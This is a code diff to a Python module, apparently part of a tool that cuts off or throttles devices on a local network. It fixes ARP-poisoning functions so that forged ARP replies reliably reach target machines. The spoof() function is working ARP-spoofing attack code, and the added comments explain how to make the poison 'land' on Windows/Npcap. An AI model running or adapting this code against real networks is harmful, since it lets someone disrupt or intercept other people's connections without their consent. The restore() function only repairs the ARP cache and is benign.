@@ -53,17 +53,27 @@ def get_mac(ip: str, timeout: float = 2.0, retries: int = 2) -> str | None:
 def spoof(target_ip: str, target_mac: str, spoof_ip: str) -> None:
     """Tell ``target`` that ``spoof_ip`` is at our MAC (one poison packet).
 
+    Sent as an explicit Layer-2 *unicast* frame addressed to the target's MAC.
+    Using scapy's L3 ``send`` here instead makes Windows/Npcap broadcast the
+    reply ("MAC address to reach destination not found") and the poison fails to
+    land, so cutoff/throttle silently do nothing. ``hwsrc``/Ether ``src`` default
+    to our own NIC MAC, which is exactly the lie we want (spoof_ip is at us).
+
     Called repeatedly by the control service while a device is cut/throttled.
     """
-    from scapy.all import ARP, send  # type: ignore
+    from scapy.all import ARP, Ether, sendp  # type: ignore
 
-    pkt = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoof_ip)
-    send(pkt, verbose=False)
+    frame = Ether(dst=target_mac) / ARP(
+        op=2, psrc=spoof_ip, pdst=target_ip, hwdst=target_mac
+    )
+    sendp(frame, verbose=False)
 
 
 def restore(target_ip: str, target_mac: str, source_ip: str, source_mac: str) -> None:
-    """Heal the ARP cache by sending the correct mapping several times."""
-    from scapy.all import ARP, send  # type: ignore
+    """Heal the ARP cache by unicasting the correct mapping several times."""
+    from scapy.all import ARP, Ether, sendp  # type: ignore
 
-    pkt = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=source_ip, hwsrc=source_mac)
-    send(pkt, count=5, verbose=False)
+    frame = Ether(dst=target_mac) / ARP(
+        op=2, psrc=source_ip, hwsrc=source_mac, pdst=target_ip, hwdst=target_mac
+    )
+    sendp(frame, count=5, inter=0.2, verbose=False)
